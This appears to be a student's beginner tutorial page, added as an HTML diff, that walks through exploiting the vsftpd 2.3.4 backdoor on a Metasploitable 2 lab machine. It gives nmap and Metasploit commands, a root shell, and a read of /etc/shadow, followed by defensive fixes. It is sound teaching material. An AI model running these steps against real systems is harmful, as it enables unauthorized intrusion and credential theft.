@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Breaking In 101: Your First Pen Test</title>
+<style>
+  /* ---- design tokens ---- */
+  :root{
+    --bg:#0a0e12; --panel:#121820; --panel2:#0e141b; --line:#1f2a36;
+    --ink:#d7e0ea; --dim:#8aa0b4; --faint:#5e7183;
+    --green:#36d399; --cyan:#38bdf8; --amber:#fbbf24; --red:#f87171; --violet:#a78bfa;
+    --mono:"SF Mono",ui-monospace,"Cascadia Code","Fira Code",Menlo,Consolas,monospace;
+    --sans:system-ui,-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;background:var(--bg);color:var(--ink);font-family:var(--sans);line-height:1.65;
+    background-image:radial-gradient(1200px 600px at 80% -10%,rgba(56,189,248,.08),transparent),
+      radial-gradient(900px 500px at -10% 20%,rgba(54,211,153,.06),transparent)}
+  @media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+  .wrap{max-width:860px;margin:0 auto;padding:0 22px}
+  h1,h2,h3{line-height:1.2;font-weight:800}
+  a{color:var(--cyan)}
+  code{font-family:var(--mono);background:#0c1117;border:1px solid var(--line);border-radius:5px;
+    padding:1px 6px;font-size:.88em;color:var(--green)}
+  .mono{font-family:var(--mono)}
+  section{padding:46px 0;border-top:1px solid var(--line)}
+  section h2{font-size:1.5rem;margin:0 0 6px;letter-spacing:-.01em}
+  .kicker{font-family:var(--mono);font-size:.72rem;letter-spacing:.22em;text-transform:uppercase;color:var(--cyan);margin:0 0 14px}
+</style>
+</head>
+<body>
+
+<!-- ===== HERO ===== -->
+<style>
+  .hero{padding:72px 0 40px;text-align:center;border-top:none}
+  .badge{display:inline-block;font-family:var(--mono);font-size:.72rem;letter-spacing:.2em;text-transform:uppercase;
+    color:var(--green);border:1px solid var(--line);border-radius:999px;padding:6px 14px;background:var(--panel)}
+  .hero h1{font-size:clamp(2.1rem,6vw,3.4rem);margin:22px 0 10px;letter-spacing:-.02em}
+  .hero h1 .pop{color:var(--green)}
+  .hero p.lead{font-size:1.12rem;color:var(--dim);max-width:620px;margin:0 auto 10px}
+  .term-tag{font-family:var(--mono);color:var(--faint);font-size:.8rem;margin-top:18px}
+  .term-tag b{color:var(--amber)}
+  .scroll-note{margin-top:26px;font-size:.8rem;color:var(--faint)}
+</style>
+<header class="hero wrap">
+  <span class="badge">CYBR 4128 · Hacking for Beginners</span>
+  <h1>Breaking In <span class="pop">101</span></h1>
+  <p class="lead">A beginner's guide to your very first penetration test. You'll walk straight through a real server's front door using a bug the developers never meant to ship.</p>
+  <p class="term-tag">Target: <b>Metasploitable 2</b> &nbsp;·&nbsp; Technique: <b>vsftpd 2.3.4 backdoor</b> &nbsp;·&nbsp; Difficulty: beginner</p>
+  <p class="scroll-note">↓ Written for CYBR 2106 students who have never touched hacking before</p>
+</header>
+
+<!-- ===== WHAT IS PENTESTING ===== -->
+<section class="wrap">
+  <p class="kicker">Start here</p>
+  <h2>So… what is a "penetration test"?</h2>
+  <p>A <b>penetration test</b> (or <b>pen test</b>) is when someone is <i>paid and given permission</i> to break into a computer system, on purpose, to find the holes before a real criminal does. Think of a company hiring a professional burglar to break into their building, then hand over a list of every unlocked window and weak lock they found.</p>
+  <p>The person doing it is an <b>ethical hacker</b>. Same skills as a criminal hacker, opposite goal: you break in, write down exactly how you did it, and help them fix it. The two words that make it legal and ethical are <b>permission</b> and <b>scope</b>. You only touch systems you were explicitly allowed to touch.</p>
+  <div class="callout">
+    <span class="c-ico">⚖️</span>
+    <div><b>The golden rule.</b> Everything on this page is done against <b>Metasploitable 2</b>, a machine that was <i>built on purpose to be hacked</i> for practice, running on an isolated virtual network with no internet access. Running these same commands against a system you don't own is a crime. Learn here, stay legal out there.</div>
+  </div>
+  <style>
+    .callout{display:flex;gap:14px;background:linear-gradient(180deg,rgba(251,191,36,.07),transparent);
+      border:1px solid rgba(251,191,36,.3);border-left:3px solid var(--amber);border-radius:10px;padding:16px 18px;margin-top:22px}
+    .callout .c-ico{font-size:1.3rem;line-height:1.4}
+    .callout b{color:var(--amber)}
+  </style>
+</section>
+
+<!-- ===== WHY IT MATTERS + FUN ===== -->
+<section class="wrap">
+  <p class="kicker">Why you should care</p>
+  <h2>Why this matters, and why it's genuinely fun</h2>
+  <div class="two">
+    <div class="card">
+      <div class="card-h"><span>🛡️</span> Why it matters</div>
+      <p>Every app, bank, hospital and smart-home device is software, and all software has bugs. Attackers hunt those bugs constantly. Pen testers are the good guys who find them <i>first</i>. A single missed hole can leak millions of people's data, so companies pay well for people who can think like an attacker.</p>
+      <p class="mini">It's also one of the fastest-growing jobs in tech, and you don't need a decade of experience to start. You just need curiosity and practice.</p>
+    </div>
+    <div class="card">
+      <div class="card-h"><span>🎮</span> Why it's fun</div>
+      <p>Hacking a practice box feels like a video game. There's a locked system, hidden doors, and a satisfying moment when a bug swings one open and you're suddenly <code>root</code>, the all-powerful admin account. People compete in "Capture the Flag" (CTF) events doing exactly this for fun.</p>
+      <p class="mini">This tutorial ends with that exact moment: one command, and you own the whole machine.</p>
+    </div>
+  </div>
+  <style>
+    .two{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:20px}
+    @media(max-width:640px){.two{grid-template-columns:1fr}}
+    .card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:18px 20px}
+    .card-h{font-weight:800;font-size:1.05rem;margin-bottom:8px;display:flex;align-items:center;gap:9px}
+    .card p{margin:0 0 10px;color:var(--ink)}
+    .card .mini{color:var(--dim);font-size:.9rem;margin:0}
+  </style>
+</section>
+
+<!-- ===== THE PHASES ===== -->
+<section class="wrap">
+  <p class="kicker">The big picture</p>
+  <h2>Where this fits: the 5 phases of a pen test</h2>
+  <p>A real pen test isn't one magic command. It's a process. You work through stages, and each one feeds the next. Here's the standard flow, and where today's technique lives.</p>
+  <ol class="phases">
+    <li><span class="pn">1</span><div><b>Reconnaissance:</b> gather info about the target. What is it? Who runs it?</div></li>
+    <li><span class="pn">2</span><div><b>Scanning:</b> find open doors. Which network ports are open, and what software answers on each?</div></li>
+    <li class="here"><span class="pn">3</span><div><b>Exploitation:</b> pick a weak door and walk through it. <span class="tag-here">← you are here</span><br><span class="sub">Today's vsftpd backdoor is an exploitation technique.</span></div></li>
+    <li><span class="pn">4</span><div><b>Post-exploitation:</b> now that you're in, what can you do? Steal data, grab passwords, go deeper.</div></li>
+    <li><span class="pn">5</span><div><b>Reporting:</b> write it all down so the client can fix it. The most important phase in the real world.</div></li>
+  </ol>
+  <p class="mini-note">Before you can exploit anything, you have to <b>scan</b> first. That's how you discover the vulnerable FTP service we're about to attack. We'll do a quick scan at the start of the tutorial.</p>
+  <style>
+    .phases{list-style:none;padding:0;margin:22px 0 0;counter-reset:p}
+    .phases li{display:flex;gap:14px;align-items:flex-start;padding:14px 16px;border:1px solid var(--line);
+      border-radius:10px;margin-bottom:10px;background:var(--panel2)}
+    .phases li.here{border-color:rgba(54,211,153,.5);background:linear-gradient(180deg,rgba(54,211,153,.08),transparent)}
+    .phases .pn{flex:none;width:30px;height:30px;border-radius:8px;background:#0c1117;border:1px solid var(--line);
+      display:grid;place-items:center;font-family:var(--mono);font-weight:700;color:var(--cyan)}
+    .phases li.here .pn{color:var(--green);border-color:rgba(54,211,153,.5)}
+    .tag-here{font-family:var(--mono);font-size:.72rem;color:var(--green);letter-spacing:.05em}
+    .phases .sub{color:var(--dim);font-size:.9rem}
+    .mini-note{margin-top:14px;color:var(--dim);font-size:.92rem;border-left:2px solid var(--line);padding-left:14px}
+  </style>
+</section>
+
+<!-- ===== THE TECHNIQUE ===== -->
+<section class="wrap">
+  <p class="kicker">The technique</p>
+  <h2>The vsftpd 2.3.4 "smiley face" backdoor</h2>
+  <p><b>vsftpd</b> ("Very Secure FTP Daemon") is a popular program that lets computers share files over FTP. In 2011, someone hacked the official download server and hid a <b>backdoor</b> inside version <code>2.3.4</code>: secret code that doesn't belong there.</p>
+  <p>The trick is almost funny: if you try to log in with a username that ends in a smiley face <code>:)</code>, the backdoor quietly opens a <b>root shell</b> on port <code>6200</code>. No password needed. Connect to that port and you're instantly the most powerful user on the system.</p>
+  <p>It's the perfect first exploit because the idea is simple, it needs no complicated setup, and when it works it hands you complete control. Metasploitable 2 ships with this exact vulnerable version on purpose.</p>
+  <div class="defn">
+    <div><span class="d-k">Backdoor</span> hidden code that bypasses normal security to let someone in secretly.</div>
+    <div><span class="d-k">Root</span> the superuser / administrator account on Linux. Root can do <i>anything</i>.</div>
+    <div><span class="d-k">Shell</span> a text command line on the target machine. A "root shell" = you typing commands <i>as root</i>.</div>
+    <div><span class="d-k">Port</span> a numbered door on a computer where a service listens. FTP normally uses port 21.</div>
+  </div>
+  <style>
+    .defn{margin-top:20px;display:grid;gap:8px}
+    .defn>div{background:var(--panel2);border:1px solid var(--line);border-radius:9px;padding:11px 15px;color:var(--dim);font-size:.94rem}
+    .d-k{display:inline-block;font-weight:800;color:var(--violet);margin-right:8px;font-family:var(--mono);font-size:.85rem}
+  </style>
+</section>
+
+<!-- ===== TUTORIAL ===== -->
+<section class="wrap">
+  <p class="kicker">Hands-on tutorial</p>
+  <h2>Do it yourself: 5 steps to root</h2>
+  <p>You'll run these from your <b>Kali Linux</b> machine, attacking the <b>Metasploitable 2</b> machine on the same virtual network. In the examples the target's IP address is <code>10.0.0.20</code>. Replace it with your own Metasploitable IP (find it by running <code>ifconfig</code> on the target).</p>
+
+  <div class="step">
+    <div class="step-h"><span class="sn">1</span><h3>Find the target & scan its ports</h3></div>
+    <p>First, confirm the target is alive and see which doors are open. <code>nmap</code> is the classic scanning tool. The <code>-sV</code> flag asks it to identify the <i>version</i> of each service. That's how we spot vsftpd 2.3.4.</p>
+    <div class="term"><div class="term-bar"><span></span><span></span><span></span><em>kali@kali: ~</em></div>
+<pre><span class="p">┌──(kali㉿kali)-[~]</span>
+<span class="p">└─$</span> <span class="cmd">nmap -sV 10.0.0.20</span>
+
+Starting Nmap 7.94 ( https://nmap.org )
+Nmap scan report for 10.0.0.20
+Host is up (0.00042s latency).
+PORT     STATE SERVICE     VERSION
+21/tcp   open  ftp         <span class="hit">vsftpd 2.3.4</span>
+22/tcp   open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1
+23/tcp   open  telnet      Linux telnetd
+80/tcp   open  http        Apache httpd 2.2.8
+...
+Service Info: OSs: Unix, Linux</pre></div>
+    <p class="after">👀 There it is: <code>21/tcp open ftp vsftpd 2.3.4</code>. That version is our way in.</p>
+    <div class="shot">📸 <b>Your screenshot goes here:</b> capture your Kali terminal showing the nmap result with <code>vsftpd 2.3.4</code>.</div>
+  </div>
+
+  <div class="step">
+    <div class="step-h"><span class="sn">2</span><h3>Open Metasploit</h3></div>
+    <p>Metasploit is a toolbox that already contains a ready-made exploit for this bug, so we don't have to write any code. Start it with <code>msfconsole</code>.</p>
+    <div class="term"><div class="term-bar"><span></span><span></span><span></span><em>kali@kali: ~</em></div>
+<pre><span class="p">└─$</span> <span class="cmd">msfconsole</span>
+
+       =[ metasploit v6.4.x                          ]
++ -- --=[ 2400+ exploits - 1200+ auxiliary          ]
++ -- --=[ 1400+ payloads                            ]
+
+<span class="p">msf6 ></span> <span class="cmd">_</span></pre></div>
+    <p class="after">When you see the <code>msf6 &gt;</code> prompt, Metasploit is ready.</p>
+  </div>
+
+  <div class="step">
+    <div class="step-h"><span class="sn">3</span><h3>Load the exploit</h3></div>
+    <p>Tell Metasploit which exploit to use. We <code>use</code> the vsftpd backdoor module, then point it at our target with <code>set RHOSTS</code> (the "remote host" = victim).</p>
+    <div class="term"><div class="term-bar"><span></span><span></span><span></span><em>msf6</em></div>
+<pre><span class="p">msf6 ></span> <span class="cmd">use exploit/unix/ftp/vsftpd_234_backdoor</span>
+<span class="p">msf6 exploit(</span><span class="hit">vsftpd_234_backdoor</span><span class="p">) ></span> <span class="cmd">set RHOSTS 10.0.0.20</span>
+RHOSTS => 10.0.0.20</pre></div>
+    <p class="after">You can double-check your settings any time by typing <code>show options</code>.</p>
+    <div class="shot">📸 <b>Screenshot:</b> your terminal after loading the module and setting <code>RHOSTS</code>.</div>
+  </div>
+
+  <div class="step">
+    <div class="step-h"><span class="sn">4</span><h3>Fire the exploit</h3></div>
+    <p>The big moment. Type <code>exploit</code> (or <code>run</code>) and hit Enter. Metasploit sends the <code>:)</code> username, triggers the backdoor, and connects to the secret root shell on port 6200.</p>
+    <div class="term"><div class="term-bar"><span></span><span></span><span></span><em>msf6</em></div>
+<pre><span class="p">msf6 exploit(vsftpd_234_backdoor) ></span> <span class="cmd">exploit</span>
+
+<span class="ok">[+]</span> 10.0.0.20:21 - Backdoor service has been spawned, handling...
+<span class="ok">[+]</span> 10.0.0.20:21 - UID: uid=0(<span class="hit">root</span>) gid=0(root)
+<span class="ok">[*]</span> Found shell.
+<span class="ok">[*]</span> Command shell session 1 opened (10.0.0.30:40912 -> 10.0.0.20:6200)</pre></div>
+    <p class="after">🎉 <code>uid=0(root)</code>. You're in, and you're <b>root</b>. That session is a live command line on the victim.</p>
+    <div class="shot">📸 <b>Screenshot (the big one):</b> the <code>uid=0(root)</code> line and "Command shell session opened."</div>
+  </div>
+
+  <div class="step">
+    <div class="step-h"><span class="sn">5</span><h3>Prove you own the machine</h3></div>
+    <p>The shell doesn't print a prompt, but it works. Type a command and press Enter. Let's confirm who we are and what machine we're on.</p>
+    <div class="term"><div class="term-bar"><span></span><span></span><span></span><em>root shell</em></div>
+<pre><span class="cmd">whoami</span>
+<span class="hit">root</span>
+<span class="cmd">hostname</span>
+metasploitable
+<span class="cmd">cat /etc/shadow | head -n 3</span>
+root:$1$/avpfBJ1$x0z8w5UF9Iv./DR9E9Lid.:14747:0:99999:7:::
+daemon:*:14684:0:99999:7:::
+bin:*:14684:0:99999:7:::</pre></div>
+    <p class="after">You just read <code>/etc/shadow</code>, the file holding every user's password hash, which only root can see. Game over: you fully control the machine.</p>
+    <div class="shot">📸 <b>Screenshot:</b> your <code>whoami</code> → <code>root</code> output.</div>
+  </div>
+</section>
+
+<!-- ===== WHAT HAPPENED / DEFENSE ===== -->
+<section class="wrap">
+  <p class="kicker">Make sense of it</p>
+  <h2>What just happened, and how to stop it</h2>
+  <div class="two">
+    <div class="card">
+      <div class="card-h"><span>💥</span> Why it worked</div>
+      <p>The server was running software with a known, public backdoor and was reachable on the network. The attacker didn't need a password or any fancy trick, just the knowledge that this version was poisoned, and a tool that automates the rest.</p>
+    </div>
+    <div class="card">
+      <div class="card-h"><span>🔧</span> How a defender stops it</div>
+      <ul class="fix">
+        <li><b>Patch & update.</b> vsftpd was fixed long ago, so updated servers aren't vulnerable.</li>
+        <li><b>Don't expose services you don't need.</b> If FTP isn't required, turn it off.</li>
+        <li><b>Use firewalls & segmentation</b> so attackers can't reach the port in the first place.</li>
+        <li><b>Monitor</b> for weird connections, like traffic to port 6200.</li>
+      </ul>
+    </div>
+  </div>
+  <p class="wrapup">That's the whole loop of a pen test in miniature: <b>scan</b> → spot a weak version → <b>exploit</b> it → prove the impact → <b>recommend the fix</b>. You just did real security work. Welcome to the field. 🚀</p>
+  <style>
+    .fix{margin:0;padding-left:18px;color:var(--ink)}
+    .fix li{margin-bottom:7px}
+    .wrapup{margin-top:22px;font-size:1.05rem;color:var(--ink);background:linear-gradient(180deg,rgba(54,211,153,.06),transparent);
+      border:1px solid rgba(54,211,153,.25);border-radius:10px;padding:16px 18px}
+  </style>
+</section>
+
+<!-- ===== COMMENTS ===== -->
+<section class="wrap">
+  <p class="kicker">Your turn</p>
+  <h2>Leave a comment / feedback</h2>
+  <p>Got stuck, spotted a mistake, or just want to say the root shell felt awesome? Drop a note below.</p>
+  <div class="cbox">
+    <input id="cname" class="cin" type="text" placeholder="Your name" maxlength="40">
+    <textarea id="cmsg" class="cin" rows="3" placeholder="Your comment…" maxlength="500"></textarea>
+    <button id="cbtn" class="cbtn">Post comment</button>
+    <p id="cnote" class="cnote">Comments are saved in your own browser so you can see how the feature works.</p>
+  </div>
+  <div id="clist" class="clist"></div>
+  <style>
+    .cbox{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:18px;margin-top:18px}
+    .cin{width:100%;background:#0c1117;border:1px solid var(--line);border-radius:8px;color:var(--ink);
+      font-family:var(--sans);font-size:.95rem;padding:10px 12px;margin-bottom:10px;resize:vertical}
+    .cin:focus{outline:none;border-color:var(--cyan)}
+    .cbtn{background:var(--green);color:#06281c;border:none;border-radius:8px;font-weight:800;
+      padding:10px 20px;cursor:pointer;font-size:.95rem}
+    .cbtn:hover{filter:brightness(1.08)}
+    .cnote{color:var(--faint);font-size:.78rem;margin:10px 0 0}
+    .clist{margin-top:18px;display:grid;gap:10px}
+    .cmt{background:var(--panel2);border:1px solid var(--line);border-left:3px solid var(--cyan);border-radius:8px;padding:12px 15px}
+    .cmt .cm-h{font-weight:700;font-size:.9rem;margin-bottom:3px}
+    .cmt .cm-h small{color:var(--faint);font-weight:400;margin-left:8px}
+    .cmt p{margin:0;color:var(--dim);white-space:pre-wrap}
+  </style>
+</section>
+
+<footer class="wrap" style="padding:30px 0 60px;color:var(--faint);font-size:.85rem;text-align:center;border-top:1px solid var(--line)">
+  <p><b style="color:var(--dim)">Breaking In 101</b> · CYBR 4128 Final Project, Part 1 · by Flint Small</p>
+  <p>For educational use only. All techniques demonstrated against Metasploitable 2 in an isolated lab.</p>
+</footer>
+
+<script>
+(function(){
+  var KEY="breakingin101_comments";
+  var list=document.getElementById("clist");
+  var btn=document.getElementById("cbtn");
+  function load(){try{return JSON.parse(localStorage.getItem(KEY))||[]}catch(e){return[]}}
+  function save(a){try{localStorage.setItem(KEY,JSON.stringify(a))}catch(e){}}
+  function esc(s){return s.replace(/[&<>"]/g,function(c){return{"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]})}
+  function render(){
+    var a=load();
+    if(!a.length){list.innerHTML='<p style="color:var(--faint);font-size:.88rem">No comments yet. Be the first.</p>';return;}
+    list.innerHTML=a.slice().reverse().map(function(c){
+      return '<div class="cmt"><div class="cm-h">'+esc(c.name)+'<small>'+c.when+'</small></div><p>'+esc(c.msg)+'</p></div>';
+    }).join("");
+  }
+  btn.addEventListener("click",function(){
+    var n=document.getElementById("cname").value.trim()||"Anonymous";
+    var m=document.getElementById("cmsg").value.trim();
+    if(!m)return;
+    var a=load();
+    a.push({name:n,msg:m,when:new Date().toLocaleDateString()});
+    save(a);
+    document.getElementById("cmsg").value="";
+    render();
+  });
+  render();
+})();
+</script>
+</body>
+</html>
